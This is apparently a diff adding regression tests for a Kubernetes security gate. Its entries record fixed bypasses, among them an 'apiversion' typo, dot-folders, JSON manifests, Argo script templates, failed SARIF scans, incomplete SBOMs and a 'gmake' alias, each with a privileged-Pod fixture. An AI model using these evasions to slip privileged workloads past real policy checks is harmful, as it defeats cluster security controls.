+      {"flow": {"time": "2026-12-08T00:01:00Z", "verdict": "FORWARDED", "IP": {"source": "10.0.1.2", "destination": "10.0.0.9"}, "l4": {"UDP": {"source_port": 53, "destination_port": 40000}}, "source": {"namespace": "kube-system", "pod_name": "coredns-7d4b9c6f5-x2x1z", "labels": ["k8s:k8s-app=kube-dns"]}, "destination": {"namespace": "shop", "pod_name": "api-7d4b9c6f5-x2x1z", "labels": ["k8s:app=api"]}, "traffic_direction": "INGRESS", "is_reply": true}, "node_name": "n1", "time": "2026-12-08T00:01:00Z"}
+- id: typo-in-a-folder
+  title: A folder passed although a privileged Pod in it was not read, because of `apiversion` for `apiVersion`
+  look: The file was named as skipped, and the run passed. Run the gate again.
+  fixed: G325
+  wrongIn:
+    gate: [0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2]
+  runs:
+  - [gate, -f, dir]
+  files:
+    dir/good.yaml: |
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: a
+        namespace: shop
+      spec:
+        automountServiceAccountToken: false
+        containers:
+        - name: a
+          image: registry.example/a@sha256:0000000000000000000000000000000000000000000000000000000000000001
+          resources:
+            requests:
+              cpu: '1'
+              memory: 64Mi
+            limits:
+              cpu: '1'
+              memory: 64Mi
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            runAsNonRoot: true
+            runAsUser: 10001
+            capabilities:
+              drop:
+              - ALL
+            seccompProfile:
+              type: RuntimeDefault
+    dir/bad.yaml: |
+      apiversion: v1
+      kind: Pod
+      metadata:
+        name: bad
+        namespace: shop
+      spec:
+        containers:
+        - name: a
+          image: x
+          securityContext:
+            privileged: true
+- id: hidden-folder
+  title: A folder passed although a folder in it whose name starts with a dot was not read
+  look: Gate what is in such folders again.
+  fixed: G332
+  wrongIn:
+    gate: [0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2]
+  runs:
+  - [gate, -f, dir]
+  files:
+    dir/good.yaml: |
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: a
+        namespace: shop
+      spec:
+        automountServiceAccountToken: false
+        containers:
+        - name: a
+          image: registry.example/a@sha256:0000000000000000000000000000000000000000000000000000000000000001
+          resources:
+            requests:
+              cpu: '1'
+              memory: 64Mi
+            limits:
+              cpu: '1'
+              memory: 64Mi
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            runAsNonRoot: true
+            runAsUser: 10001
+            capabilities:
+              drop:
+              - ALL
+            seccompProfile:
+              type: RuntimeDefault
+    dir/.prod/bad.yaml: |
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: bad
+        namespace: shop
+      spec:
+        containers:
+        - name: a
+          image: x
+          securityContext:
+            privileged: true
+- id: json-in-a-folder
+  title: A folder passed although a manifest in it that is written in JSON was not read
+  look: Audit the JSON files again. They were not named.
+  fixed: G351
+  wrongIn:
+    audit: [0.1.1, 0.2.0, 0.2.1, 0.2.2, 0.2.3, 0.3.0, 0.3.1, 0.4.0, 0.5.0, 0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2]
+    gate: [0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2]
+  runs:
+  - [audit, -f, dir]
+  - [gate, -f, dir]
+  files:
+    dir/good.yaml: |
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: a
+        namespace: shop
+      spec:
+        automountServiceAccountToken: false
+        containers:
+        - name: a
+          image: registry.example/a@sha256:0000000000000000000000000000000000000000000000000000000000000001
+          resources:
+            requests:
+              cpu: '1'
+              memory: 64Mi
+            limits:
+              cpu: '1'
+              memory: 64Mi
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            runAsNonRoot: true
+            runAsUser: 10001
+            capabilities:
+              drop:
+              - ALL
+            seccompProfile:
+              type: RuntimeDefault
+    dir/bad.json: |
+      {
+       "apiVersion": "v1",
+       "kind": "Pod",
+       "metadata": {
+        "name": "bad",
+        "namespace": "shop"
+       },
+       "spec": {
+        "containers": [
+         {
+          "name": "a",
+          "image": "x",
+          "securityContext": {
+           "privileged": true
+          }
+         }
+        ]
+       }
+      }
+- id: script-of-a-workflow
+  title: A privileged script in an Argo Workflow passed
+  look: Containers that stand in `script` were not seen. Audit your Workflows again.
+  fixed: G355
+  wrongIn:
+    audit: [0.1.1, 0.2.0, 0.2.1, 0.2.2, 0.2.3, 0.3.0, 0.3.1, 0.4.0, 0.5.0, 0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2]
+    gate: [0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2]
+  runs:
+  - [audit, -f, flow.yaml]
+  - [gate, -f, flow.yaml]
+  files:
+    flow.yaml: |
+      apiVersion: argoproj.io/v1alpha1
+      kind: Workflow
+      metadata:
+        name: x
+        namespace: shop
+      spec:
+        entrypoint: a
+        templates:
+        - name: a
+          script:
+            image: x
+            command:
+            - sh
+            source: id
+            securityContext:
+              privileged: true
+- id: scan-that-failed
+  title: The report of a code scanner that had failed was read as one without findings
+  look: 'A SARIF file with `executionSuccessful: false` says that the scan did not work. Look whether yours have it.'
+  fixed: G465
+  wrongIn:
+    gate: [0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0, 0.11.0, 0.11.1, 0.12.0]
+    code report: [0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0, 0.11.0, 0.11.1, 0.12.0]
+  runs:
+  - [gate, -f, pod.yaml, --sarif-report, scan.sarif]
+  - [code, report, -s, scan.sarif]
+  files:
+    pod.yaml: |
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: a
+        namespace: shop
+      spec:
+        automountServiceAccountToken: false
+        containers:
+        - name: a
+          image: registry.example/a@sha256:0000000000000000000000000000000000000000000000000000000000000001
+          resources:
+            requests:
+              cpu: '1'
+              memory: 64Mi
+            limits:
+              cpu: '1'
+              memory: 64Mi
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            runAsNonRoot: true
+            runAsUser: 10001
+            capabilities:
+              drop:
+              - ALL
+            seccompProfile:
+              type: RuntimeDefault
+    scan.sarif: |
+      {
+       "$schema": "https://json.schemastore.org/sarif-2.1.0.json",
+       "version": "2.1.0",
+       "runs": [
+        {
+         "tool": {
+          "driver": {
+           "name": "CodeQL",
+           "version": "1",
+           "rules": []
+          }
+         },
+         "results": [],
+         "invocations": [
+          {
+           "executionSuccessful": false,
+           "exitCode": 1
+          }
+         ]
+        }
+       ]
+      }
+- id: incomplete-sbom
+  title: A CycloneDX report that calls itself incomplete was read as one without vulnerabilities
+  look: Look for `compositions` with the aggregate `incomplete` in the reports that you gave to the gate.
+  fixed: G466
+  wrongIn:
+    gate: [0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0, 0.11.0, 0.11.1, 0.12.0]
+    vuln report: [0.6.0, 0.7.0, 0.7.1, 0.9.1, 0.9.2, 0.10.0, 0.11.0, 0.11.1, 0.12.0]
+  runs:
+  - [gate, -f, pod.yaml, --scanner-report, scan.json]
+  - [vuln, report, -r, scan.json]
+  files:
+    pod.yaml: |
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: a
+        namespace: shop
+      spec:
+        automountServiceAccountToken: false
+        containers:
+        - name: a
+          image: registry.example/a@sha256:0000000000000000000000000000000000000000000000000000000000000001
+          resources:
+            requests:
+              cpu: '1'
+              memory: 64Mi
+            limits:
+              cpu: '1'
+              memory: 64Mi
+          securityContext:
+            allowPrivilegeEscalation: false
+            readOnlyRootFilesystem: true
+            runAsNonRoot: true
+            runAsUser: 10001
+            capabilities:
+              drop:
+              - ALL
+            seccompProfile:
+              type: RuntimeDefault
+    scan.json: |
+      {
+       "bomFormat": "CycloneDX",
+       "specVersion": "1.6",
+       "version": 1,
+       "metadata": {
+        "component": {
+         "type": "container",
+         "name": "registry.example/a:1",
+         "bom-ref": "r"
+        }
+       },
+       "components": [
+        {
+         "type": "library",
+         "name": "x",
+         "version": "1",
+         "purl": "pkg:pypi/x@1",
+         "bom-ref": "x"
+        }
+       ],
+       "vulnerabilities": [],
+       "compositions": [
+        {
+         "aggregate": "incomplete",
+         "assemblies": [
+          "r"
+         ]
+        }
+       ]
+      }
+- id: gmake
+  title: '`verify` allowed `gmake`, which ran a target that applies a privileged Pod'
+  look: '`make` was read, and the same program by its other name was not. Look at what those targets apply.'
+  fixed: G458
+  wrongIn:
+    verify: [0.10.0, 0.11.0, 0.11.1, 0.12.0]
+  runs:
+  - [verify, --command, gmake -C mk deploy]
+  files:
+    mk/Makefile: "deploy:\n\tkubectl apply -f bad.yaml\n"
+    mk/bad.yaml: |
+      apiVersion: v1
+      kind: Pod
+      metadata:
+        name: bad
+        namespace: shop
+      spec:
+        containers:
+        - name: a
+          image: x
+          securityContext:
+            privileged: true
